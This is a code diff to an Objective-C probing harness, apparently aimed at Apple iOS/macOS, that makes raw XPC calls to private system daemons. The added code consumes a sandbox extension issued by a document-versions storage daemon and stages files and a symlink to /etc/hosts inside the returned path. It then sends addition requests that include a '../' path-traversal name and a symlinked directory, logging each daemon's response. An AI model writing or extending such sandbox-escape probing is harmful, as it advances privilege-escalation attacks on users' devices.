@@ -203,7 +203,14 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
         { "com.apple.nesessionmanager", "NetworkExtension session mgr" },
         { "com.apple.symptomsd", "Symptom diagnostics" },
         { "com.apple.analyticsd", "CoreAnalytics daemon" },
-        { "com.apple.pasteboard.pasted", "Pasteboard daemon" }
+        { "com.apple.pasteboard.pasted", "Pasteboard daemon" },
+        { "com.apple.CARenderServer", "QuartzCore render server" },
+        { "com.apple.cache_delete", "CacheDelete daemon (27.2 container.md)" },
+        { "com.apple.diagnosticd", "Diagnostic daemon" },
+        { "com.apple.mediaremoted.xpc", "MediaRemote daemon" },
+        { "com.apple.appledepthd", "AppleDepth daemon (27.2 container.md)" },
+        { "com.apple.SharedWebCredentials", "SharedWebCredentials daemon" },
+        { "com.apple.iconservices", "IconServices daemon" }
     };
     size_t count = sizeof(services) / sizeof(services[0]);
     for (size_t i = 0; i < count; i++) {
@@ -314,6 +321,18 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
             [figProbeOut addObject:[NSString stringWithFormat:@"%s=%@", figKeys[fi], fRep]];
         }
         [report appendFormat:@"  mediaplaybackd figKeys: [%@]\n", [figProbeOut componentsJoinedByString:@" | "]];
+
+        // Probe FigNSXPCConnection directly against mediaplaybackd without invoking raw C FigXPC stubs
+        Class fnxCls = NSClassFromString(@"FigNSXPCConnection");
+        if (fnxCls && [fnxCls instancesRespondToSelector:@selector(initWithMachServiceName:options:)]) {
+            id fnx = [(id)[fnxCls alloc] initWithMachServiceName:@"com.apple.coremedia.mediaplaybackd.bytestream.xpc" options:0];
+            [report appendFormat:@"  FigNSXPCConnection(mediaplaybackd) init=%p cls=%@\n",
+             (__bridge void *)fnx, fnx ? NSStringFromClass([fnx class]) : @"nil"];
+            SEL invSel = NSSelectorFromString(@"invalidate");
+            if (fnx && [fnx respondsToSelector:invSel]) {
+                ((void (*)(id, SEL))[fnx methodForSelector:invSel])(fnx, invSel);
+            }
+        }
 
         xpc_object_t tccMsg = xpc->dictCreate(NULL, NULL, 0);
         xpc->dictSetString(tccMsg, "function", "TCCAccessCopyInformation");
@@ -1735,9 +1754,39 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                     [openIface setClasses:gsReplyCls forSelector:listPathSel argumentIndex:1 ofReply:YES];
                                 } @catch (NSException *ex) { (void)ex; }
                             }
-                            // Run createAdditionInStorage directly on the live open session using both remoteID and returned num
+                            // Run createAdditionInStorage directly on the live open session using staged paths inside stagingPrefix
                             if (openedStorageNum) {
                                 int64_t sidCandidates[2] = { (int64_t)testRemoteId, openedStorageNum.longLongValue };
+                                // Obtain live stagingPrefix + sandbox extension for st_dev/volUuid on nxOpen
+                                __block NSString *liveStgPfx = nil;
+                                __block int64_t liveStgSbH = -1;
+                                if (stgMd.name != NULL && fhStatRc == 0) {
+                                    uint8_t ubytes2[16] = {0};
+                                    NSString *vStr2 = nil;
+                                    [xpcURL getResourceValue:&vStr2 forKey:NSURLVolumeUUIDStringKey error:nil];
+                                    NSUUID *vUuid2 = vStr2 ? [[NSUUID alloc] initWithUUIDString:vStr2] : nil;
+                                    if (vUuid2) [vUuid2 getUUIDBytes:ubytes2];
+                                    NSData *uData2 = [NSData dataWithBytes:ubytes2 length:16];
+                                    dispatch_semaphore_t stgSem = dispatch_semaphore_create(0);
+                                    id pStg = [nxOpen remoteObjectProxyWithErrorHandler:^(NSError *err) {
+                                        (void)err;
+                                        dispatch_semaphore_signal(stgSem);
+                                    }];
+                                    ((void (*)(id, SEL, int32_t, id, void (^)(NSString *, NSData *, NSError *)))objc_msgSend)(
+                                        pStg, stgPfxSel, (int32_t)fhSt.st_dev, vUuid2 ?: (id)uData2, ^(NSString *pfx, NSData *extD, NSError *e) {
+                                            (void)e;
+                                            if (pfx && extD.length > 0 && ((const char *)extD.bytes)[extD.length - 1] == '\0') {
+                                                typedef int64_t (*KPSbConsume4)(const char *);
+                                                KPSbConsume4 sc4 = (KPSbConsume4)dlsym(RTLD_DEFAULT, "sandbox_extension_consume");
+                                                liveStgSbH = sc4 ? sc4((const char *)extD.bytes) : -1;
+                                                liveStgPfx = [pfx copy];
+                                            }
+                                            dispatch_semaphore_signal(stgSem);
+                                        });
+                                    dispatch_semaphore_wait(stgSem, dispatch_time(DISPATCH_TIME_NOW, 800 * NSEC_PER_MSEC));
+                                }
+                                [report appendFormat:@"  NSXPC(same-nx) liveStgPfx=%@ sbH=%lld\n", liveStgPfx ?: @"nil", liveStgSbH];
+
                                 if (protocol_getMethodDescription(gsProto, crAddSel, YES, YES).name != NULL) {
                                     NSString *stgFile = [cacheDir stringByAppendingPathComponent:@"kp5_nsxpc_stage.txt"];
                                     [@"nsxpc_stage_body" writeToFile:stgFile atomically:YES encoding:NSUTF8StringEncoding error:nil];
@@ -1771,6 +1820,114 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                         }
                                     }
                                     [[NSFileManager defaultManager] removeItemAtPath:stgFile error:nil];
+
+                                    // Real staged file + symlinked directory inside liveStgPfx with sid=testRemoteId
+                                    if (liveStgPfx) {
+                                        [[NSFileManager defaultManager] createDirectoryAtPath:liveStgPfx withIntermediateDirectories:YES attributes:nil error:nil];
+                                        NSString *realStgFile = [liveStgPfx stringByAppendingPathComponent:@"kp5_stg_reg.txt"];
+                                        NSError *sfErr = nil;
+                                        BOOL sfWrote = [@"staged_inside_rev_prefix" writeToFile:realStgFile atomically:YES encoding:NSUTF8StringEncoding error:&sfErr];
+                                        [report appendFormat:@"  NSXPC(staged) writeFile=%d err=%@\n", (int)sfWrote, sfErr ? sfErr.localizedDescription : @"none"];
+
+                                        NSString *realStgDir = [liveStgPfx stringByAppendingPathComponent:@"kp5_stg_dir"];
+                                        [[NSFileManager defaultManager] createDirectoryAtPath:realStgDir withIntermediateDirectories:YES attributes:nil error:nil];
+                                        [@"inner_body" writeToFile:[realStgDir stringByAppendingPathComponent:@"inner.txt"] atomically:YES encoding:NSUTF8StringEncoding error:nil];
+                                        symlink("/etc/hosts", [realStgDir stringByAppendingPathComponent:@"sym_hosts"].fileSystemRepresentation);
+
+                                        struct { const char *label; NSString *path; BOOL isDir; NSString *addName; } stgCases[] = {
+                                            { "stgReg", realStgFile, NO, @"kp5_stg_reg_add" },
+                                            { "stgRegTrav", realStgFile, NO, @"../kp5_stg_trav" },
+                                            { "stgDirSym", realStgDir, YES, @"kp5_stg_dir_add" }
+                                        };
+                                        for (size_t sci = 0; sci < sizeof(stgCases) / sizeof(stgCases[0]); sci++) {
+                                            int sfd = open(stgCases[sci].path.fileSystemRepresentation, O_RDONLY);
+                                            if (sfd < 0) {
+                                                [report appendFormat:@"  NSXPC(staged %s) open_err=%d\n", stgCases[sci].label, errno];
+                                                continue;
+                                            }
+                                            NSFileHandle *sfh = [[NSFileHandle alloc] initWithFileDescriptor:sfd closeOnDealloc:YES];
+                                            __block NSString *scRes = @"WAIT";
+                                            __block NSString *createdUrl = nil;
+                                            dispatch_semaphore_t scSem = dispatch_semaphore_create(0);
+                                            id pSc = [nxOpen remoteObjectProxyWithErrorHandler:^(NSError *err) {
+                                                scRes = [NSString stringWithFormat:@"XPCERR(%ld:%@)", (long)err.code, err.localizedDescription];
+                                                dispatch_semaphore_signal(scSem);
+                                            }];
+                                            NSDictionary *scInfo = @{
+                                                @"kGSAdditionName": stgCases[sci].addName,
+                                                @"kGSAdditionNameSpace": @"com.apple.documentversions"
+                                            };
+                                            void (^scBlk)(NSDictionary *, NSData *, NSData *, NSError *) = ^(NSDictionary *info, NSData *cd1, NSData *cd2, NSError *e) {
+                                                id uVal = info[@"kGSAdditionURL"];
+                                                if (uVal) createdUrl = [uVal description];
+                                                NSString *d2Prev = @"";
+                                                if (cd2.length > 0 && ((const char *)cd2.bytes)[cd2.length - 1] == '\0') {
+                                                    d2Prev = [NSString stringWithFormat:@"('%s')", (const char *)cd2.bytes];
+                                                }
+                                                scRes = [NSString stringWithFormat:@"info=%lu keys=[%@] d1=%lu d2=%lu%@ err=%@",
+                                                         (unsigned long)info.count,
+                                                         info ? [[info allKeys] componentsJoinedByString:@","] : @"",
+                                                         (unsigned long)cd1.length, (unsigned long)cd2.length, d2Prev,
+                                                         e ? e.localizedDescription : @"none"];
+                                                dispatch_semaphore_signal(scSem);
+                                            };
+                                            ((void (*)(id, SEL, int64_t, NSFileHandle *, NSDictionary *, void (^)(NSDictionary *, NSData *, NSData *, NSError *)))objc_msgSend)(
+                                                pSc, crAddSel, (int64_t)testRemoteId, sfh, scInfo, scBlk);
+                                            dispatch_semaphore_wait(scSem, dispatch_time(DISPATCH_TIME_NOW, 1000 * NSEC_PER_MSEC));
+                                            [sfh closeFile];
+                                            [report appendFormat:@"  NSXPC(staged %s) createAddition: %@ url=%@\n",
+                                             stgCases[sci].label, scRes, createdUrl ?: @"nil"];
+                                        }
+                                        [[NSFileManager defaultManager] removeItemAtPath:realStgFile error:nil];
+                                        [[NSFileManager defaultManager] removeItemAtPath:realStgDir error:nil];
+                                    }
+                                }
+
+                                // List + get + setOptions + mergeInfo on the live same-nx sid=1 session
+                                if (protocol_getMethodDescription(gsProto, listStSel, YES, YES).name != NULL) {
+                                    __block NSString *sameListRes = @"WAIT";
+                                    dispatch_semaphore_t lSem = dispatch_semaphore_create(0);
+                                    id pL = [nxOpen remoteObjectProxyWithErrorHandler:^(NSError *err) {
+                                        sameListRes = [NSString stringWithFormat:@"XPCERR(%ld:%@)", (long)err.code, err.localizedDescription];
+                                        dispatch_semaphore_signal(lSem);
+                                    }];
+                                    void (^lBlk)(NSArray *, NSData *, NSData *, id, NSError *) = ^(NSArray *arr, NSData *ld1, NSData *ld2, id st, NSError *e) {
+                                        sameListRes = [NSString stringWithFormat:@"cnt=%ld d1=%lu d2=%lu st=%@ err=%@",
+                                                       arr ? (long)arr.count : -1L, (unsigned long)ld1.length, (unsigned long)ld2.length,
+                                                       st ? @"Y" : @"N", e ? e.localizedDescription : @"none"];
+                                        dispatch_semaphore_signal(lSem);
+                                    };
+                                    ((void (*)(id, SEL, int64_t, NSString *, uint64_t, uint64_t, NSData *, void (^)(NSArray *, NSData *, NSData *, id, NSError *)))objc_msgSend)(
+                                        pL, listStSel, (int64_t)testRemoteId, @"com.apple.documentversions", 0ULL, 0ULL, nil, lBlk);
+                                    dispatch_semaphore_wait(lSem, dispatch_time(DISPATCH_TIME_NOW, 800 * NSEC_PER_MSEC));
+                                    [report appendFormat:@"  NSXPC(same-nx sid=%llu) listAdditions: %@\n", testRemoteId, sameListRes];
+                                }
+
+                                SEL getOneSel = NSSelectorFromString(@"getAdditionInStorage:andNameSpace:named:completionHandler:");
+                                SEL setOptSel = NSSelectorFromString(@"setAdditionOptionsInStorage:nameSpace:additionName:value:reply:");
+                                SEL mergeInfoSel = NSSelectorFromString(@"mergeAdditionInfoValueInStorage:nameSpace:additionName:value:reply:");
+                                [report appendFormat:@"  NSXPC extraSigs2: getOne=%@ setOpt=%@ merge=%@\n",
+                                 repSigDesc(getOneSel), repSigDesc(setOptSel), repSigDesc(mergeInfoSel)];
+                                if (protocol_getMethodDescription(gsProto, setOptSel, YES, YES).name != NULL) {
+                                    __block NSString *optRes = @"WAIT";
+                                    dispatch_semaphore_t oSem3 = dispatch_semaphore_create(0);
+                                    id pOpt = [nxOpen remoteObjectProxyWithErrorHandler:^(NSError *err) {
+                                        optRes = [NSString stringWithFormat:@"XPCERR(%ld:%@)", (long)err.code, err.localizedDescription];
+                                        dispatch_semaphore_signal(oSem3);
+                                    }];
+                                    ((void (*)(id, SEL, int64_t, NSString *, NSString *, uint64_t, void (^)(NSError *)))objc_msgSend)(
+                                        pOpt, setOptSel, (int64_t)testRemoteId, @"com.apple.documentversions", @"kp5_stg_reg_add", 1ULL, ^(NSError *e) {
+                                            optRes = [NSString stringWithFormat:@"err=%@", e ? e.localizedDescription : @"none"];
+                                            dispatch_semaphore_signal(oSem3);
+                                        });
+                                    dispatch_semaphore_wait(oSem3, dispatch_time(DISPATCH_TIME_NOW, 800 * NSEC_PER_MSEC));
+                                    [report appendFormat:@"  NSXPC(same-nx sid=%llu) setOptions: %@\n", testRemoteId, optRes];
+                                }
+
+                                if (liveStgSbH >= 0) {
+                                    typedef int (*KPSbRelease4)(int64_t);
+                                    KPSbRelease4 sr4 = (KPSbRelease4)dlsym(RTLD_DEFAULT, "sandbox_extension_release");
+                                    if (sr4) sr4(liveStgSbH);
                                 }
                                 if (protocol_getMethodDescription(gsProto, closeStSel, YES, YES).name != NULL) {
                                     ((void (*)(id, SEL, int64_t))objc_msgSend)(pOpen, closeStSel, (int64_t)testRemoteId);
